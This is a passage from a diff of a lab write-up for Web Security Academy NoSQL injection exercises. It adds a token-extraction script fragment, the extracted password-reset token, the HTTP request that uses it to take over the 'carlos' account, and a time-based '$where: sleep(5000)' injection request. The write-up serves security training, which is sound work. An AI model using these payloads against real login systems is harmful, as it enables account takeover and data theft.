+
+```
+key[0] = _id
+key[1] = username
+key[2] = password
+key[3] = email
+key[4] = changePwd
+key[5] = aaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+```
+
+Python script to extract the changePwd token:
 
 ```python
 #!/usr/bin/env python3
@@ -353,47 +717,78 @@ for pos in range(length):
 print(f"\n{FIELD} = {val}")
 ```
 
-**Screenshots:**
+Token extraction output:
 
-![Lab open](images/04-exploiting-nosql-operator-injection-unknown-fields/01-open.png)
+```
+length = 16
+changePwd = c878182cO4b6387F
+```
 
-![Burp — send carlos login to Repeater](images/04-exploiting-nosql-operator-injection-unknown-fields/02-send-login-carlos-repeater.png)
+Using the token in the forgot-password endpoint:
 
-![Repeater — $where false → invalid credentials](images/04-exploiting-nosql-operator-injection-unknown-fields/03-where-false-invalid-credentials.png)
+```http
+GET /forgot-password?changePwd=c878182c04b6387f HTTP/2
+Host: 0a15008a04a7e85680728a1d00400087.web-security-academy.net
+Cookie: session=Jdhkvf2nzasPiGugmbSkaPBEsZjuS5Vj
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a15008a04a7e85680728a1d00400087.web-security-academy.net/Login
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0
+Te: trailers
+```
 
-![Repeater — $where true → account locked](images/04-exploiting-nosql-operator-injection-unknown-fields/04-where-true-account-locked.png)
-
-![Forgot password — submit carlos](images/04-exploiting-nosql-operator-injection-unknown-fields/05-forgot-password-carlos.png)
-
-![Password reset — email confirmation](images/04-exploiting-nosql-operator-injection-unknown-fields/06-reset-email-confirmation.png)
-
-![Python — enumerate keys, extract changePwd token](images/04-exploiting-nosql-operator-injection-unknown-fields/07-enumerate-keys-extract-changepwd-token.png)
-
-![Burp — use changePwd token in forgot-password](images/04-exploiting-nosql-operator-injection-unknown-fields/08-use-changepwd-token-forgot-password.png)
-
-![Set new password — carlos](images/04-exploiting-nosql-operator-injection-unknown-fields/09-set-new-password-carlos.png)
-
-![Login — carlos with new password](images/04-exploiting-nosql-operator-injection-unknown-fields/10-login-carlos-new-password.png)
-
-![logged in as carlos](images/04-exploiting-nosql-operator-injection-unknown-fields/11-completed-carlos.png)
+After setting a new password, logging in as carlos succeeds.
 
 </details>
 
 ---
 
 <details>
-<summary>5. NoSQL injection — time-based</summary>
-
-**What I did:**
-
-1. Send `$where` with a sleep/delay → response delayed (~5s observed), confirming injection through timing alone.
-
-**Why it worked:** when neither content nor status codes change, response time still encodes the boolean answer.
+<summary>5. NoSQL injection - time-based</summary>
 
 **Screenshots:**
 
-![Time-based test — wait response sleep 5000](images/05-time-based/01-wait-response-sleep-5000.png)
+![Time-based test - wait response sleep 5000](images/05-time-based/01-wait-response-sleep-5000.png)
+![Response delay - 5184ms](images/05-time-based/02-response-delay-5184ms.png)
 
-![Response delay — 5184ms](images/05-time-based/02-response-delay-5184ms.png)
+The lab has a blind NoSQL injection vulnerability where neither content nor status codes change, so response time is used as a boolean oracle.
+
+Time-based injection payload:
+
+```http
+POST /login HTTP/2
+Host: 0a15008a04a7e85680728a1d00400087.web-security-academy.net
+Cookie: session=Jdhkvf2nzasPiGugmbSkaPBEsZjuS5Vj
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a15008a04a7e85680728a1d00400087.web-security-academy.net/Login
+Content-Type: application/json
+Content-Length: 71
+Origin: https://0a15008a04a7e85680728a1d00400087.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+
+{
+  "username": "carlos",
+  "password": {
+    "$ne": "test"
+  },
+  "$where": "sleep(5000)"
+}
+```
+
+Response delay is approximately 5184ms, confirming blind injection through timing alone.
 
 </details>
